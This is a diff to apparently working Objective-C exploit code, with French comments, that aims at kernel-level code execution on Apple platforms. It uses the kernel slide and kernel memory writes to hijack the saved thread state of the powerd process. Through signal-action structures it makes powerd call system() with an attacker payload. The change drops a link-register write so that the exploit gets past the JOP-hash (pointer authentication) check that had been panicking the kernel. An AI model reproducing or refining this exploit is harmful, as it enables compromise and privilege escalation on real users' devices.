@@ -1939,7 +1939,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         uint64_t slide = info.kernelSlide;
         mach_port_t selfThreadName = mach_thread_self();
         [self writeRunLog:[NSString stringWithFormat:
-            @"B1b_SYNC v202 slide=%#llx selfpid=%d thread_name=%u tro=%#lx "
+            @"B1b_SYNC v203 slide=%#llx selfpid=%d thread_name=%u tro=%#lx "
             @"chunk=%ld",
             slide, getpid(), (unsigned)selfThreadName, troOffset, troChunk]];
 
@@ -2015,7 +2015,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             goto b1b_done;
         }
 
-        // ===== S39 (v202): premier fil eligible, budget d'operations reduit =====
+        // ===== S39 (v203): sans ecriture de lr (le hash JOP couvre lr) =====
         //
         // v200 a mesure l'appel systeme du fil de powerd :
         //   S37_SYSCALL pc=0x245f091e4 m24=d2803350 m28=d4001001
@@ -2050,6 +2050,15 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         //   - un armement incomplet declenche un NETTOYAGE immediat : un
         //     ps_sigact/ps_trampact pose sans charge utile ferait appeler
         //     system() avec une chaine invalide.
+        //
+        // v203 retire l'ecriture de lr.  Le panic du 31/12 06:10:53 le dit :
+        //   JOP Hash Mismatch Detected (PC, CPSR, or LR corruption)
+        //   at pc 0x24556ca80, lr 0x24557f1a4 (saved state: 0xffffffe12ba12580)
+        //   Panicked task: pid 51: powerd
+        // L'en-tete du fork est explicite : le hash JOP couvre x16/x17/pc/lr/
+        // cpsr, et le fork n'ecrit que x[18..28] et l'etat NEON.  Les runs
+        // precedents ne paniquaient pas parce que le fil ne se reveillait
+        // jamais : le contexte n'etait jamais valide.
         {
             int (^wF2B)(uint64_t, uint64_t) = ^int(uint64_t a, uint64_t v) {
                 for (int i = 0; i < 5; i++) {
@@ -2366,7 +2375,10 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                     [self writeRunLog:[NSString stringWithFormat:
                         @"S39_QUIESCE status=%d ops=%d", qst, b1bOps]];
 
-                    wF2B(bSaved + 0xf8, exitAddr);
+                    // PAS d'ecriture de lr : le hash JOP de l'etat
+                    // sauvegarde couvre x16/x17/pc/lr/cpsr, et le
+                    // modifier fait paniquer le noyau a la livraison
+                    // (mesure du 31/12 06:10:53).
                     int wAct = wF2B(actAddr, payloadAddr);
                     b1bOps += 2;
                     uint64_t w548 = 0;
